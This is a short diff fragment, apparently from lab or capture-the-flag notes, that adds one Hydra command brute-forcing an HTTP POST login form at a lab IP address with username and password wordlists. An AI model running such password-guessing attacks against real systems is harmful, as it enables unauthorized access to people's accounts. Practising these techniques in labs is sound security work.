@@ -115,7 +115,7 @@ qwerty123
 
 
 
-
+hydra -L ids.txt -P pass.txt 10.129.95.192/ http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
 
 
 
